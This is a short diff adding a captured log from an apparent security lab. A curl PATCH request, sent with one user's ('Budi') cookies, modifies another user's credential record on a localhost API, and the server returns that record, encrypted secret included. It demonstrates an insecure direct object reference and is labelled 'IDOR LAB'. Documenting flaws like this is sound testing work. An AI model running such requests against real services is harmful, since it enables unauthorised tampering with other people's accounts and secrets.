@@ -1,0 +1,5 @@
+$ curl.exe -i -b .lab/budi.txt -X PATCH -H "Content-Type: application/json" -d '{"notes":"Diubah oleh Budi (IDOR LAB)"}' http://localhost:3000/api/v1/credentials/22
+HTTP/1.1 200 OK
+content-type: application/json
+
+{"id":22,"service":"lab-ani-aktif.contoh.test","category":"work","username":"ani-operator","encryptedSecret":"U2FsdGVkX19LabAniAktifCipher01=","isActive":true,"notes":"Diubah oleh Budi (IDOR LAB)","createdAt":"2026-12-21T12:57:36.098Z","pemilikId":"nRlSn5B1xlYYE2UAmRGoOzE2jU8AwwcW"}
